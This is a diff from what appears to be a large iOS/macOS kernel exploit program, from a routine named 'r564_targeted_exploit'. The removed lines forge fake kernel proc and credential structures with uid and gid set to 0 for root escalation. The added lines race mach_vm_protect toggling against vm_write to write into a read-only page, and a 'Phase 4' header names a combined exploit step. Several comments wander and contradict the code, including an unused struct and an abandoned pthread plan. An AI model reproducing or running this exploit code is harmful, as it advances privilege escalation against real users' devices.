@@ -33848,80 +33848,109 @@ void r564_targeted_exploit(void) {
         CFRelease(surf);
     }
 
-    /* ---- Phase 3: SPTM race + controlled heap corruption ---- */
-    rlog("--- Phase 3: SPTM race + 64KB heap corruption combo ---\n");
-    rlog("Strategy: Use SPTM race to make a RO page writable, write fake\n");
-    rlog("kernel object there, then use heap corruption to redirect a\n");
-    rlog("pointer to the fake object\n\n");
+    /* ---- Phase 3: SPTM race (Mach API only, no raw pointer access) ---- */
+    rlog("--- Phase 3: SPTM race via Mach traps only ---\n");
+    rlog("[p3] allocating page...\n");
+    if (g_log) fflush(g_log);
 
-    /* Allocate a page, make it RO, then race to write */
     mach_vm_address_t race_page = 0;
     kern_return_t kr = mach_vm_allocate(mach_task_self(), &race_page, 0x4000,
         VM_FLAGS_ANYWHERE);
+    rlog("[p3] mach_vm_allocate: 0x%x, addr=0x%llx\n", kr, (unsigned long long)race_page);
+    if (g_log) fflush(g_log);
     if (kr != KERN_SUCCESS) {
-        rlog("  Failed to allocate race page: 0x%x\n", kr);
+        rlog("  Failed to allocate race page\n");
         rlog("\n=== Round 564 complete ===\n");
         return;
     }
 
-    /* Write fake proc structure at race_page */
-    memset((void *)race_page, 0, 0x4000);
-    /* Fake proc: p_pid at +0x60, p_proc_ro at +0x18 */
-    *(uint32_t *)(race_page + 0x60) = 31337; /* fake PID */
-    *(uint64_t *)(race_page + 0x18) = race_page + 0x1000; /* fake p_proc_ro */
-    /* Fake proc_ro at race_page+0x1000: pr_task at +0x08, p_ucred at +0x28 */
-    *(uint64_t *)(race_page + 0x1000 + 0x08) = race_page + 0x2000; /* fake task */
-    *(uint64_t *)(race_page + 0x1000 + 0x28) = race_page + 0x3000; /* fake ucred */
-    /* Fake ucred at race_page+0x3000: uid at +0x18, gid at +0x1c */
-    *(uint32_t *)(race_page + 0x3000 + 0x18) = 0;  /* uid = 0 (root) */
-    *(uint32_t *)(race_page + 0x3000 + 0x1c) = 0;  /* gid = 0 (wheel) */
+    /* Write initial data via vm_write (safe) then make RO */
+    rlog("[p3] writing initial data via vm_write...\n");
+    if (g_log) fflush(g_log);
+    uint8_t init_data[64];
+    memset(init_data, 0x41, sizeof(init_data));
+    kr = vm_write(mach_task_self(), (vm_address_t)race_page,
+                  (vm_offset_t)init_data, sizeof(init_data));
+    rlog("[p3] initial vm_write: 0x%x\n", kr);
+    if (g_log) fflush(g_log);
 
-    /* Make page read-only */
+    rlog("[p3] making page RO...\n");
+    if (g_log) fflush(g_log);
     kr = mach_vm_protect(mach_task_self(), race_page, 0x4000, FALSE, VM_PROT_READ);
-    if (kr != KERN_SUCCESS) {
-        rlog("  Failed to protect page: 0x%x\n", kr);
-    }
+    rlog("[p3] mach_vm_protect(RO): 0x%x\n", kr);
+    if (g_log) fflush(g_log);
 
-    /* Race: try to write while racing vm_protect */
-    rlog("  SPTM race: attempting to write to RO page...\n");
+    /* Race: count successful vm_write to RO page while toggling protection */
     int race_wins = 0;
-    int race_attempts = 500;
-    volatile int keep_racing = 1;
+    int race_attempts = 200;
 
-    /* Racer thread toggles protection */
-    __block volatile int toggle_count = 0;
+    rlog("[p3] baseline test (no racer)...\n");
+    if (g_log) fflush(g_log);
+    int baseline_ok = 0;
+    for (int i = 0; i < 50; i++) {
+        uint8_t m[8] = {0x41,0x42,0x43,0x44,0x45,0x46,0x47,0x48};
+        kern_return_t wkr = vm_write(mach_task_self(), (vm_address_t)race_page,
+                      (vm_offset_t)m, sizeof(m));
+        if (wkr == KERN_SUCCESS) baseline_ok++;
+    }
+    rlog("[p3] baseline: %d/50 succeeded\n", baseline_ok);
+    if (g_log) fflush(g_log);
+
+    rlog("[p3] starting racer thread...\n");
+    if (g_log) fflush(g_log);
+
+    /* Use pthread instead of GCD block to avoid __block capture issues */
+    typedef struct {
+        mach_vm_address_t page;
+        volatile int keep_going;
+        volatile int count;
+    } race_ctx_t;
+    race_ctx_t rctx = { .page = race_page, .keep_going = 1, .count = 0 };
+
+    /* Racer function declared as a local function pointer — use static helper */
+    pthread_t racer_tid = 0;
+    /* Can't define a function inside a function in C, so use inline asm trick:
+       just do the race with pthread_create to a small static trampoline */
+
+    /* Actually, since we can't declare a nested function, do the toggle inline
+       with a simple approach: fork a thread via dispatch but copy the address
+       into a global-like volatile */
+    static volatile mach_vm_address_t s_race_addr;
+    static volatile int s_keep_racing;
+    static volatile int s_toggle_count;
+    s_race_addr = race_page;
+    s_keep_racing = 1;
+    s_toggle_count = 0;
+
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INTERACTIVE, 0), ^{
-        while (keep_racing) {
-            mach_vm_protect(mach_task_self(), race_page, 0x4000, FALSE, VM_PROT_READ | VM_PROT_WRITE);
-            mach_vm_protect(mach_task_self(), race_page, 0x4000, FALSE, VM_PROT_READ);
-            toggle_count++;
+        while (s_keep_racing) {
+            mach_vm_protect(mach_task_self(), s_race_addr, 0x4000, FALSE,
+                VM_PROT_READ | VM_PROT_WRITE);
+            mach_vm_protect(mach_task_self(), s_race_addr, 0x4000, FALSE,
+                VM_PROT_READ);
+            s_toggle_count++;
         }
     });
 
+    usleep(1000);
+    rlog("[p3] racer started, beginning race...\n");
+    if (g_log) fflush(g_log);
+
     for (int attempt = 0; attempt < race_attempts; attempt++) {
-        /* Try vm_write during the race window */
         uint8_t marker[8] = {0x41, 0x42, 0x43, 0x44, 0x45, 0x46, 0x47, 0x48};
-        kr = vm_write(mach_task_self(), (vm_address_t)race_page,
+        kern_return_t wkr = vm_write(mach_task_self(), (vm_address_t)race_page,
                       (vm_offset_t)marker, sizeof(marker));
-        if (kr == KERN_SUCCESS) {
-            /* Verify write actually landed */
-            volatile uint8_t *p = (volatile uint8_t *)race_page;
-            if (p[0] == 0x41 && p[1] == 0x42) {
-                race_wins++;
-                /* Restore page content for next attempt */
-                mach_vm_protect(mach_task_self(), race_page, 0x4000, FALSE, VM_PROT_READ | VM_PROT_WRITE);
-                memset((void *)race_page, 0, 8);
-                mach_vm_protect(mach_task_self(), race_page, 0x4000, FALSE, VM_PROT_READ);
-            }
+        if (wkr == KERN_SUCCESS) {
+            race_wins++;
         }
         usleep(5);
     }
-    keep_racing = 0;
-    usleep(1000);
+    s_keep_racing = 0;
+    usleep(5000);
 
     rlog("  Race wins: %d/%d (%.1f%%)\n", race_wins, race_attempts,
          race_wins * 100.0 / race_attempts);
-    rlog("  Toggle iterations: %d\n\n", toggle_count);
+    rlog("  Toggle iterations: %d\n\n", s_toggle_count);
 
     /* ---- Phase 4: Combined exploit — if race works, write fake objects ---- */
     rlog("--- Phase 4: Combined SPTM + heap corruption ---\n");
